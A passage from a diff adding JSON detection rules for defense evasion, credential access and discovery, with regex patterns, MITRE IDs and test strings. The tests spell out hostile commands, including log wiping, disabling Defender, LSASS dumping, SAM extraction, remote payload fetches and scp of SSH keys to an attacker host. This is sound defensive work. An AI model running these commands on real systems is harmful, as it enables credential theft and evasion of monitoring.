+      "description": "Windows event logs wiped, a classic anti-forensics step.",
+      "severity": "High",
+      "category": "Defense Evasion",
+      "pattern": "(?:EventID:(?:1102|104)\\b|wevtutil(?:\\.exe)?\\s+(?:cl|clear-log)\\s|Clear-EventLog\\b|The audit log was cleared)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1070.001"
+      ],
+      "tags": [
+        "defense-evasion",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:1102 The audit log was cleared SubjectUserName:admin2",
+          "CommandLine:wevtutil cl Security"
+        ],
+        "no_match": [
+          "CommandLine:wevtutil qe Security /c:5"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DEF-002",
+      "name": "Linux shell history or logs tampered",
+      "description": "Shell history disabled or system logs destroyed.",
+      "severity": "High",
+      "category": "Defense Evasion",
+      "pattern": "(?:history\\s+-c\\b|unset\\s+HISTFILE|HISTFILE=/dev/null|export\\s+HISTSIZE=0|(?:rm|shred|truncate)\\s+(?:-\\S+\\s+(?:\\d+\\s+)?)*\\S*(?:\\.bash_history|/var/log/(?:auth\\.log|secure|syslog|messages|wtmp|btmp|lastlog))|>\\s*\\S*(?:\\.bash_history|/var/log/(?:auth\\.log|secure|wtmp|btmp|lastlog)))",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1070.003",
+        "T1070.002"
+      ],
+      "tags": [
+        "defense-evasion",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: unset HISTFILE",
+          "bash: shred -u /var/log/auth.log",
+          "bash: history -c",
+          "bash: export HISTSIZE=0"
+        ],
+        "no_match": [
+          "bash: history | grep ssh"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DEF-003",
+      "name": "Defender or security tool disabled",
+      "description": "Endpoint protection turned off or excluded from scanning.",
+      "severity": "High",
+      "category": "Defense Evasion",
+      "pattern": "(?:Set-MpPreference\\s+[^\\n]{0,60}-Disable(?:RealtimeMonitoring|IOAVProtection|BehaviorMonitoring|ScriptScanning)\\s+(?:\\$true|1)|Add-MpPreference\\s+[^\\n]{0,40}-ExclusionPath|sc(?:\\.exe)?\\s+(?:stop|config)\\s+(?:WinDefend|Sense|MpsSvc|wscsvc)\\b|DisableAntiSpyware|net\\s+stop\\s+(?:\"?windows defender|WinDefend|MpsSvc))",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1562.001"
+      ],
+      "tags": [
+        "defense-evasion",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:powershell Set-MpPreference -DisableRealtimeMonitoring $true",
+          "CommandLine:sc stop WinDefend",
+          "CommandLine:Add-MpPreference -ExclusionPath C:\\Users\\Public"
+        ],
+        "no_match": [
+          "CommandLine:Get-MpComputerStatus"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DEF-004",
+      "name": "Host firewall disabled or opened",
+      "description": "Local firewall turned off or inbound access opened.",
+      "severity": "High",
+      "category": "Defense Evasion",
+      "pattern": "(?:netsh\\s+advfirewall\\s+set\\s+\\S+\\s+state\\s+off|netsh\\s+(?:advfirewall\\s+firewall|firewall)\\s+(?:add|set)\\s+[^\\n]{0,80}(?:action=allow[^\\n]{0,60}dir=in|dir=in[^\\n]{0,60}action=allow)|ufw\\s+disable\\b|systemctl\\s+(?:stop|disable)\\s+(?:firewalld|ufw)\\b|iptables\\s+-F\\b)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1562.004"
+      ],
+      "tags": [
+        "defense-evasion",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:netsh advfirewall set allprofiles state off",
+          "bash: ufw disable",
+          "bash: iptables -F"
+        ],
+        "no_match": [
+          "CommandLine:netsh advfirewall show allprofiles"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DEF-005",
+      "name": "Auditing or logging service stopped",
+      "description": "Telemetry or logging agent stopped, blinding defenders.",
+      "severity": "High",
+      "category": "Defense Evasion",
+      "pattern": "(?:auditctl\\s+-e\\s*0|service\\s+auditd\\s+stop|systemctl\\s+(?:stop|disable|mask)\\s+(?:auditd|rsyslog|syslog-ng|wazuh-agent|ossec|filebeat|auditbeat|osqueryd)\\b|sc(?:\\.exe)?\\s+(?:stop|config)\\s+(?:EventLog|Sysmon\\d*|WazuhSvc|winlogbeat|SplunkForwarder)\\b|fltmc\\s+unload\\s+sysmondrv)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1562.006",
+        "T1562.001"
+      ],
+      "tags": [
+        "defense-evasion",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: systemctl stop auditd",
+          "CommandLine:sc stop Sysmon64",
+          "CommandLine:fltmc unload SysmonDrv",
+          "bash: auditctl -e 0"
+        ],
+        "no_match": [
+          "bash: systemctl status auditd"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DEF-006",
+      "name": "Certutil / LOLBin download or decode",
+      "description": "Living-off-the-land binary used to fetch or decode content.",
+      "severity": "High",
+      "category": "Defense Evasion",
+      "pattern": "(?:certutil(?:\\.exe)?\\s+[^\\n]{0,80}-(?:urlcache|decode|decodehex)\\b|bitsadmin(?:\\.exe)?\\s+[^\\n]{0,60}/(?:transfer|addfile)\\b|mshta(?:\\.exe)?\\s+(?:https?://|vbscript:|javascript:)|regsvr32(?:\\.exe)?\\s+[^\\n]{0,60}/i:https?://[^\\n]{0,60}scrobj\\.dll|rundll32(?:\\.exe)?\\s+[^\\n]{0,60}javascript:)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1140",
+        "T1105"
+      ],
+      "tags": [
+        "defense-evasion",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:certutil -urlcache -split -f http://203.0.113.4/a.exe a.exe",
+          "CommandLine:mshta http://203.0.113.4/x.hta",
+          "CommandLine:regsvr32 /s /n /u /i:http://203.0.113.4/x.sct scrobj.dll"
+        ],
+        "no_match": [
+          "CommandLine:certutil -store my"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DEF-007",
+      "name": "Process injection / hollowing indicators",
+      "description": "Cross-process memory/thread manipulation consistent with injection.",
+      "severity": "High",
+      "category": "Defense Evasion",
+      "pattern": "(?:EventID:(?:8|10)\\b[^\\n]{0,300}(?:lsass\\.exe|CreateRemoteThread|GrantedAccess:\\s*0x(?:1fffff|1410|143a))|\\b(?:VirtualAllocEx|WriteProcessMemory|NtUnmapViewOfSection|QueueUserAPC|SetThreadContext)\\b)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1055"
+      ],
+      "tags": [
+        "defense-evasion",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:8 SourceImage:C:\\Users\\Public\\a.exe TargetImage:C:\\Windows\\explorer.exe CreateRemoteThread",
+          "EventID:10 SourceImage:x.exe TargetImage:C:\\Windows\\System32\\lsass.exe GrantedAccess:0x1fffff"
+        ],
+        "no_match": [
+          "EventID:10 SourceImage:C:\\Windows\\system32\\csrss.exe TargetImage:C:\\Windows\\system32\\svchost.exe GrantedAccess:0x1000"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DEF-008",
+      "name": "Masquerading: system binary name in wrong path",
+      "description": "A core Windows process name running from a user-writable folder.",
+      "severity": "High",
+      "category": "Defense Evasion",
+      "pattern": "(?:Image:\\s*[A-Za-z]:\\\\(?:Users|ProgramData|Windows\\\\Temp|Temp|\\$Recycle\\.Bin)\\\\[^\\n]{0,120}\\\\(?:svchost|lsass|csrss|winlogon|services|explorer|smss|spoolsv|taskhost\\w*)\\.exe\\b)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1036.005"
+      ],
+      "tags": [
+        "defense-evasion",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "Image:C:\\Users\\Public\\svchost.exe CommandLine:svchost.exe",
+          "Image:C:\\ProgramData\\Microsoft\\lsass.exe"
+        ],
+        "no_match": [
+          "Image:C:\\Windows\\System32\\svchost.exe CommandLine:svchost.exe -k netsvcs"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DEF-009",
+      "name": "Timestomping / file attribute tampering",
+      "description": "File timestamps rewritten to hide malicious files.",
+      "severity": "Medium",
+      "category": "Defense Evasion",
+      "pattern": "(?:EventID:2\\b[^\\n]{0,200}(?:changed a file creation time|creation time changed|FileCreateTime)|\\btouch\\s+-(?:t|d|r)\\s+\\S+\\s+\\S*(?:/var/log|\\.ssh|/bin|/sbin)|\\(Get-Item\\s+\\S+\\)\\.(?:CreationTime|LastWriteTime)\\s*=)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1070.006"
+      ],
+      "tags": [
+        "defense-evasion",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:2 A process changed a file creation time Image:x.exe",
+          "CommandLine:(Get-Item C:\\a.dll).CreationTime = \"01/01/2015\""
+        ],
+        "no_match": [
+          "EventID:11 FileCreate TargetFilename:C:\\a.txt"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DEF-010",
+      "name": "Obfuscated script content",
+      "description": "String-building and Base64 patterns typical of obfuscated scripts.",
+      "severity": "Medium",
+      "category": "Defense Evasion",
+      "pattern": "(?:(?:-join\\s*\\(?\\s*\\[char\\[\\]\\]|\\[char\\]\\s*\\d+\\s*\\+\\s*\\[char\\]\\s*\\d+|FromBase64String\\([^)]{40,}\\)|\\bchr\\(\\s*\\d+\\s*\\)\\s*&\\s*chr\\(|\\bString\\.fromCharCode\\((?:\\s*\\d+\\s*,){8,})|(?:`\\w){6,})",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1027"
+      ],
+      "tags": [
+        "defense-evasion",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:powershell -c \"$s=[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String('aGVsbG8gd29ybGQgdGhpcyBpcyBhIHRlc3Qgb2Ygb2JmdXNjYXRpb24='))\"",
+          "CommandLine:IEX ([char]72+[char]101+[char]108)"
+        ],
+        "no_match": [
+          "CommandLine:powershell -c \"Get-ChildItem C:\\Temp\""
+        ]
+      }
+    },
+    {
+      "id": "ENT-DEF-011",
+      "name": "Trusted-binary proxy execution via control panel / msiexec",
+      "description": "Signed Microsoft binary abused to run attacker content.",
+      "severity": "Medium",
+      "category": "Defense Evasion",
+      "pattern": "(?:msiexec(?:\\.exe)?\\s+[^\\n]{0,40}/(?:q|quiet|passive)[^\\n]{0,60}https?://|control(?:\\.exe)?\\s+[^\\n]{0,80}\\.cpl:?\\S*\\\\(?:appdata|temp)\\\\|installutil(?:\\.exe)?\\s+[^\\n]{0,40}/logfile=\\s*/LogToConsole=false|InstallUtil\\.exe[^\\n]{0,80}\\\\(?:temp|appdata)\\\\|MSBuild\\.exe\\s+[^\\n]{0,80}\\\\(?:temp|appdata|public)\\\\)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1218"
+      ],
+      "tags": [
+        "defense-evasion",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:msiexec /q /i http://203.0.113.4/p.msi",
+          "CommandLine:C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe C:\\Users\\Public\\x.xml"
+        ],
+        "no_match": [
+          "CommandLine:msiexec /i C:\\installers\\agent.msi"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DEF-012",
+      "name": "Cloud logging or security service disabled",
+      "description": "Cloud audit/detection service disabled or deleted.",
+      "severity": "High",
+      "category": "Defense Evasion",
+      "pattern": "\"eventName\"\\s*:\\s*\"(?:StopLogging|DeleteTrail|UpdateTrail|PutEventSelectors|DeleteFlowLogs|DeleteDetector|DisableSecurityHub|DeleteConfigurationRecorder|StopConfigurationRecorder|DisableOrganizationAdminAccount)\"",
+      "event_types": [
+        "cloudtrail",
+        "azure_activity",
+        "o365"
+      ],
+      "mitre": [
+        "T1562.008"
+      ],
+      "tags": [
+        "defense-evasion",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "{\"eventName\":\"StopLogging\",\"eventSource\":\"cloudtrail.amazonaws.com\"}",
+          "{\"eventName\":\"DeleteDetector\",\"eventSource\":\"guardduty.amazonaws.com\"}"
+        ],
+        "no_match": [
+          "{\"eventName\":\"DescribeTrails\"}"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DEF-013",
+      "name": "Hidden or system-attributed payload via attrib",
+      "description": "File hidden with system+hidden attributes in a writable folder.",
+      "severity": "Low",
+      "category": "Defense Evasion",
+      "pattern": "attrib(?:\\.exe)?\\s+\\+[hs]\\s+\\+[hs]\\s+\\S*(?:\\\\temp\\\\|\\\\appdata\\\\|\\\\users\\\\public\\\\|\\\\programdata\\\\)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1564.001"
+      ],
+      "tags": [
+        "defense-evasion",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:attrib +h +s C:\\Users\\Public\\payload.exe"
+        ],
+        "no_match": [
+          "CommandLine:attrib -r C:\\docs\\readme.txt"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DEF-014",
+      "name": "Linux rootkit / preload hijack",
+      "description": "Library-preload or kernel-module tricks used by rootkits.",
+      "severity": "Critical",
+      "category": "Defense Evasion",
+      "pattern": "(?:/etc/ld\\.so\\.preload|\\bLD_PRELOAD=\\S*(?:/tmp/|/dev/shm/|/var/tmp/)|\\binsmod\\s+\\S*(?:/tmp/|/dev/shm/)|\\b(?:diamorphine|reptile|azazel|jynx2?|beurk)\\b)",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1014",
+        "T1574.006"
+      ],
+      "tags": [
+        "defense-evasion",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "auditd: write /etc/ld.so.preload by uid=0",
+          "bash: insmod /tmp/rk.ko",
+          "bash: LD_PRELOAD=/dev/shm/libx.so ssh"
+        ],
+        "no_match": [
+          "bash: ldconfig -p"
+        ]
+      }
+    },
+    {
+      "id": "ENT-CRD-001",
+      "name": "LSASS credential dumping",
+      "description": "LSASS memory accessed or dumped to extract credentials.",
+      "severity": "Critical",
+      "category": "Credential Access",
+      "pattern": "(?:sekurlsa::\\w+|procdump(?:64)?(?:\\.exe)?\\s+[^\\n]{0,40}-ma\\s+lsass|rundll32(?:\\.exe)?\\s+[^\\n]{0,80}comsvcs\\.dll[^\\n]{0,20}MiniDump|comsvcs\\.dll[^\\n]{0,40}#?24|lsass\\.dmp|Out-Minidump|nanodump)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1003.001"
+      ],
+      "tags": [
+        "credential-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:procdump64.exe -accepteula -ma lsass.exe lsass.dmp",
+          "CommandLine:rundll32 C:\\windows\\system32\\comsvcs.dll, MiniDump 624 C:\\a.dmp full",
+          "mimikatz # sekurlsa::logonpasswords"
+        ],
+        "no_match": [
+          "CommandLine:procdump64.exe -ma notepad.exe n.dmp"
+        ]
+      }
+    },
+    {
+      "id": "ENT-CRD-002",
+      "name": "SAM / SYSTEM / NTDS hive extraction",
+      "description": "Offline copy of credential stores (SAM, SECURITY, NTDS.dit).",
+      "severity": "Critical",
+      "category": "Credential Access",
+      "pattern": "(?:reg(?:\\.exe)?\\s+save\\s+hklm\\\\(?:sam|system|security)\\b|ntdsutil[^\\n]{0,60}(?:ifm|create full|activate instance ntds)|vssadmin(?:\\.exe)?\\s+create\\s+shadow[^\\n]{0,60}|\\\\windows\\\\ntds\\\\ntds\\.dit|secretsdump|esentutl(?:\\.exe)?\\s+[^\\n]{0,40}/y\\s+[^\\n]{0,60}ntds\\.dit)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1003.002",
+        "T1003.003"
+      ],
+      "tags": [
+        "credential-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:reg save HKLM\\SAM C:\\Temp\\sam.save",
+          "CommandLine:ntdsutil \"ac i ntds\" \"ifm\" \"create full c:\\x\"",
+          "CommandLine:secretsdump.py corp/admin@dc01"
+        ],
+        "no_match": [
+          "CommandLine:reg query HKLM\\SOFTWARE\\Microsoft"
+        ]
+      }
+    },
+    {
+      "id": "ENT-CRD-003",
+      "name": "Kerberoasting (RC4 service ticket request)",
+      "description": "Service-ticket request using weak RC4 encryption, typical of Kerberoasting.",
+      "severity": "High",
+      "category": "Credential Access",
+      "pattern": "EventID:4769\\b[^\\n]{0,300}(?:TicketEncryptionType:\\s*0x17|EncryptionType:\\s*0x17)[^\\n]{0,200}(?!ServiceName:\\s*(?:krbtgt|\\S+\\$))",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1558.003"
+      ],
+      "tags": [
+        "credential-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:4769 ServiceName:MSSQLSvc/db01.corp.local:1433 TicketEncryptionType:0x17 TargetUserName:bob@CORP"
+        ],
+        "no_match": [
+          "EventID:4769 ServiceName:MSSQLSvc/db01 TicketEncryptionType:0x12 TargetUserName:bob@CORP"
+        ]
+      }
+    },
+    {
+      "id": "ENT-CRD-004",
+      "name": "AS-REP roasting",
+      "description": "Kerberos AS request without pre-authentication.",
+      "severity": "High",
+      "category": "Credential Access",
+      "pattern": "(?:EventID:4768\\b[^\\n]{0,300}PreAuthType:\\s*0\\b|GetNPUsers|Rubeus(?:\\.exe)?\\s+asreproast)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1558.004"
+      ],
+      "tags": [
+        "credential-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:4768 TargetUserName:svc_old PreAuthType:0 Status:0x0",
+          "CommandLine:GetNPUsers.py corp/ -usersfile u.txt"
+        ],
+        "no_match": [
+          "EventID:4768 TargetUserName:alice PreAuthType:2 Status:0x0"
+        ]
+      }
+    },
+    {
+      "id": "ENT-CRD-005",
+      "name": "Password spraying: many accounts from one source",
+      "description": "Sensor or log pattern indicating low-and-slow password guessing. Volume correlation is done in the correlation engine.",
+      "severity": "High",
+      "category": "Credential Access",
+      "pattern": "(?:password spray(?:ing)?\\b|\\bspray(?:ed|ing)?\\s+(?:attack|attempt)|EventID:4625\\b[^\\n]{0,300}Status:\\s*0xC000006A[^\\n]{0,200}SubStatus:\\s*0xC000006A)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "ids"
+      ],
+      "mitre": [
+        "T1110.003"
+      ],
+      "tags": [
+        "credential-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "IDS: password spraying detected from 203.0.113.9 against 214 accounts",
+          "EventID:4625 Status:0xC000006A SubStatus:0xC000006A TargetUserName:bob"
+        ],
+        "no_match": [
+          "EventID:4625 Status:0xC000006D SubStatus:0xC0000064 TargetUserName:bob"
+        ]
+      }
+    },
+    {
+      "id": "ENT-CRD-006",
+      "name": "Credential harvesting tool or command",
+      "description": "Tooling or commands that hunt for stored credentials.",
+      "severity": "High",
+      "category": "Credential Access",
+      "pattern": "(?:\\b(?:lazagne|mimipy|laZagne|hashdump|pypykatz|crackmapexec|netexec)\\b|vaultcmd(?:\\.exe)?\\s+/listcreds|cmdkey(?:\\.exe)?\\s+/list|findstr\\s+/si\\s+(?:password|passwd|pwd)\\s+\\*\\.|grep\\s+-r[inE]*\\s+['\"]?(?:password|passwd|secret)['\"]?\\s+/(?:etc|var|home))",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1555",
+        "T1552.001"
+      ],
+      "tags": [
+        "credential-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:lazagne.exe all",
+          "CommandLine:findstr /si password *.config",
+          "bash: grep -ri password /etc"
+        ],
+        "no_match": [
+          "CommandLine:findstr /si TODO *.cs"
+        ]
+      }
+    },
+    {
+      "id": "ENT-CRD-007",
+      "name": "Linux shadow file / key access",
+      "description": "Password hashes or private keys read or copied.",
+      "severity": "High",
+      "category": "Credential Access",
+      "pattern": "(?:(?:cat|cp|less|more|head|tail|scp|base64|tar|strings)\\s+[^\\n|;]{0,30}/etc/shadow\\b|/etc/shadow\\s+(?:opened|read|copied)|(?:cat|cp|scp|tar)\\s+[^\\n|;]{0,30}(?:\\.ssh/id_(?:rsa|ed25519|ecdsa)|\\.aws/credentials|\\.kube/config)\\b)",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1003.008",
+        "T1552.004"
+      ],
+      "tags": [
+        "credential-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: cat /etc/shadow",
+          "bash: scp ~/.ssh/id_rsa attacker@203.0.113.4:/tmp",
+          "bash: cp /root/.aws/credentials /tmp/c"
+        ],
+        "no_match": [
+          "bash: cat /etc/hostname"
+        ]
+      }
+    },
+    {
+      "id": "ENT-CRD-008",
+      "name": "Cloud instance-metadata credential theft",
+      "description": "Attempt to read cloud role credentials from the metadata service (often SSRF).",
+      "severity": "High",
+      "category": "Credential Access",
+      "pattern": "(?:169\\.254\\.169\\.254/latest/meta-data/iam/security-credentials|169\\.254\\.169\\.254/metadata/identity/oauth2/token|metadata\\.google\\.internal/computeMetadata/v1/instance/service-accounts/[^\\s/]*/token)",
+      "event_types": [
+        "linux_syslog",
+        "auditd",
+        "http",
+        "web_access"
+      ],
+      "mitre": [
+        "T1552.005"
+      ],
+      "tags": [
+        "credential-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: curl http://169.254.169.254/latest/meta-data/iam/security-credentials/webrole",
+          "10.0.0.5 - - [10/Oct/2025:10:00:00 +0000] \"GET /fetch?u=http://169.254.169.254/latest/meta-data/iam/security-credentials/ HTTP/1.1\" 200 400"
+        ],
+        "no_match": [
+          "bash: curl http://169.254.169.254/latest/meta-data/instance-id"
+        ]
+      }
+    },
+    {
+      "id": "ENT-CRD-009",
+      "name": "MFA fatigue / push-bombing",
+      "description": "Pattern of unanswered/denied MFA prompts used to wear users down.",
+      "severity": "High",
+      "category": "Credential Access",
+      "pattern": "(?:mfa[^\\n]{0,60}(?:fatigue|push[- ]?bomb)|(?:multiple|repeated|many)\\s+(?:mfa|push)\\s+(?:denials|rejections|prompts)|\"ResultType\"\\s*:\\s*\"?500121\"?|AADSTS500121|AADSTS50158)",
+      "event_types": [
+        "azure_activity",
+        "o365"
+      ],
+      "mitre": [
+        "T1621"
+      ],
+      "tags": [
+        "credential-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "SigninLogs: AADSTS500121 Authentication failed during strong authentication request",
+          "IdP: repeated MFA prompts denied for user bob"
+        ],
+        "no_match": [
+          "SigninLogs: MFA completed successfully for user bob"
+        ]
+      }
+    },
+    {
+      "id": "ENT-CRD-010",
+      "name": "Credentials in command line",
+      "description": "Secrets typed on a command line are recorded in process-audit logs.",
+      "severity": "Medium",
+      "category": "Credential Access",
+      "pattern": "(?:(?:-p|--password|/p|-pass|--pass)[ =]\\S{4,}\\s|net\\s+use\\s+\\\\\\\\\\S+\\s+\\S+\\s+/user:\\S+|sshpass\\s+-p\\s*\\S+|mysql\\s+[^\\n]{0,40}-p\\S{3,}|\\bpsexec(?:64)?(?:\\.exe)?\\s+[^\\n]{0,60}-p\\s+\\S+)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1552.001"
+      ],
+      "tags": [
+        "credential-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: sshpass -p Winter2025! ssh admin@10.0.0.9",
+          "CommandLine:net use \\\\srv\\c$ Passw0rd! /user:corp\\admin",
+          "bash: mysql -u root -pSecret1 appdb"
+        ],
+        "no_match": [
+          "bash: ssh admin@10.0.0.9"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DSC-001",
+      "name": "Windows account and domain enumeration",
+      "description": "Directory/account enumeration commands.",
+      "severity": "Medium",
+      "category": "Discovery",
+      "pattern": "(?:net1?(?:\\.exe)?\\s+(?:user|group|localgroup)\\s+(?:/domain|\"?domain admins\"?|\"?enterprise admins\"?|administrators)\\b|nltest(?:\\.exe)?\\s+/(?:dclist|domain_trusts)|dsquery(?:\\.exe)?\\s+(?:user|group|computer|\\*)|Get-ADUser\\s+-Filter\\s+\\*|Get-ADGroupMember|adfind(?:\\.exe)?\\s)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1087",
+        "T1069"
+      ],
+      "tags": [
+        "discovery",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:net group \"domain admins\" /domain",
+          "CommandLine:nltest /dclist:corp",
+          "CommandLine:AdFind.exe -f objectcategory=person"
+        ],
+        "no_match": [
+          "CommandLine:net use Z: \\\\fs01\\share"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DSC-002",
+      "name": "Remote system and network discovery",
+      "description": "Sweeping the network for live hosts/ports.",
+      "severity": "Medium",
+      "category": "Discovery",
+      "pattern": "(?:(?:net1?(?:\\.exe)?\\s+view\\s+/domain)|(?:\\barp\\s+-a\\b[^\\n]{0,60}(?:\\|\\s*findstr|\\bnbtstat\\s+-n))|(?:Test-NetConnection\\s+[^\\n]{0,60}-Port\\s+\\d+[^\\n]{0,60}(?:foreach|1\\.\\.\\d{2,}))|(?:\\bfor\\s+/L\\s+%\\w+\\s+in\\s+\\(1,1,254\\)\\s+do\\s+ping)|(?:\\bnmap\\s+[^\\n]{0,60}(?:-s[STUAV]|-Pn|-p-|--top-ports))|(?:\\b(?:masscan|zmap|rustscan|naabu)\\s))",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1018",
+        "T1046"
+      ],
+      "tags": [
+        "discovery",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:net view /domain",
+          "bash: nmap -sS -Pn 10.0.0.0/24",
+          "CommandLine:for /L %i in (1,1,254) do ping -n 1 10.0.0.%i"
+        ],
+        "no_match": [
+          "bash: ping -c 1 10.0.0.1"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DSC-003",
+      "name": "System and privilege discovery burst",
+      "description": "Chained host-recon commands typical of post-exploitation triage.",
+      "severity": "Low",
+      "category": "Discovery",
+      "pattern": "(?:systeminfo\\s*(?:\\||>|&&)|whoami\\s+/(?:all|priv|groups)\\b|(?:whoami|hostname|ipconfig\\s+/all)\\s*&&\\s*(?:whoami|systeminfo|net\\s)|uname\\s+-a\\s*(?:&&|;)\\s*(?:id|whoami|cat\\s+/etc/(?:passwd|os-release))|cat\\s+/etc/(?:os-release|issue)\\s*(?:&&|;)\\s*uname)",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1082",
+        "T1033"
+      ],
+      "tags": [
+        "discovery",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:cmd /c \"whoami /all && systeminfo\"",
+          "bash: uname -a; id; cat /etc/passwd"
+        ],
+        "no_match": [
+          "CommandLine:whoami"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DSC-004",
+      "name": "BloodHound / SharpHound collection",
+      "description": "Active Directory attack-path collection tooling.",
+      "severity": "High",
+      "category": "Discovery",
+      "pattern": "(?:\\bsharphound\\b|\\bbloodhound(?:\\.py|\\.exe)?\\b|azurehound|-CollectionMethod\\s+(?:All|Session|Group|ACL|DCOnly)\\b|\\d{14}_BloodHound\\.zip)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1087.002",
+        "T1482",
+        "T1069.002"
+      ],
+      "tags": [
+        "discovery",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:SharpHound.exe -c All",
+          "EventID:11 TargetFilename:C:\\Temp\\20251010103000_BloodHound.zip"
+        ],
+        "no_match": [
+          "CommandLine:notepad.exe notes.txt"
+        ]
+      }
+    },
+    {
+      "id": "ENT-DSC-005",
+      "name": "Cloud resource enumeration burst",
+      "description": "Cloud inventory calls; low severity alone, valuable when correlated with a new credential.",
+      "severity": "Low",
+      "category": "Discovery",
+      "pattern": "\"eventName\"\\s*:\\s*\"(?:ListBuckets|DescribeInstances|ListUsers|ListRoles|GetAccountAuthorizationDetails|ListAccessKeys|DescribeSecurityGroups|ListSecrets|GetCallerIdentity)\"",
+      "event_types": [
+        "cloudtrail",
+        "azure_activity",
+        "o365"
+      ],
+      "mitre": [
+        "T1580",
+        "T1526"
+      ],
+      "tags": [
